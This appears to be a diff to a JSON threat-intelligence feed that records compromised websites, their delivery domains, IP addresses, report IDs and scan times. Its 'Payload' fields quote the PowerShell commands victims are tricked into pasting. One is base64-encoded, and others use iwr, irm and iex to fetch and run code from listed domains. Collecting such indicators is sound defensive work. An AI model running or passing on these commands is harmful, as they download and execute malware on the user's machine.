@@ -1,5 +1,47 @@
 [
   {
+    "UrlDomain": "loveworldvirtualchurch.org.uk",
+    "DeliveryUrl": [
+      "sky.dolcefantasia.us",
+      "productionmaza.cfd"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "159.195.54.9"
+    ],
+    "Related": [],
+    "Payload": "powershell powershell -E \"LgAoACcASQAnACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADYAOQApACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADgAOAApACkAKABpAHIAbQAgAHAAbwBzAHQAZQBsAGUAYwB0AGkAbwBuAC4AYwBvAG0AKQAKAAoA\";                                 Submit Request #385i42",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxo26n9b15ah0omlmbma8jo7",
+    "ScannedAt": "2026-12-15T02:04:44.554000+00:00"
+  },
+  {
+    "UrlDomain": "mrsurdushayari.com",
+    "DeliveryUrl": [
+      "ballardinteractive.com"
+    ],
+    "PayloadUrl": [
+      "https://ballardinteractive.com/OT",
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "IP": [
+      "172.67.188.247"
+    ],
+    "Related": [
+      {
+        "Value": "nersdeoyioyrpr.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "iwr https://ballardinteractive[.]com/OT -UseBasicParsing | Out-Null;iex(irm nersdeoyioyrpr[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://ballardinteractive.com/OT",
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "ReportId": "cmxo26j32159s0oml439fxy5d",
+    "ScannedAt": "2026-12-15T02:04:39.154000+00:00"
+  },
+  {
     "UrlDomain": "www.primoautoparts.com.au",
     "DeliveryUrl": [
       "browser.older-codes.beer"
@@ -12264,24 +12306,5 @@
     ],
     "ReportId": "cmxfkd33j01bn0omlqyiauz29",
     "ScannedAt": "2026-12-09T03:23:42.489000+00:00"
-  },
-  {
-    "UrlDomain": "designsister.com.au",
-    "DeliveryUrl": [
-      "cloflare-codes.beer"
-    ],
-    "PayloadUrl": [
-      "https://cloflare-codes.beer/3391307b41b6502c"
-    ],
-    "IP": [
-      "27.50.67.245"
-    ],
-    "Related": [],
-    "Payload": "irm 'cloflare-codes.beer/3391307b41b6502c'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://cloflare-codes.beer/3391307b41b6502c"
-    ],
-    "ReportId": "cmxfi7x3801a20omlob76oifw",
-    "ScannedAt": "2026-12-09T02:23:42.197000+00:00"
   }
 ]
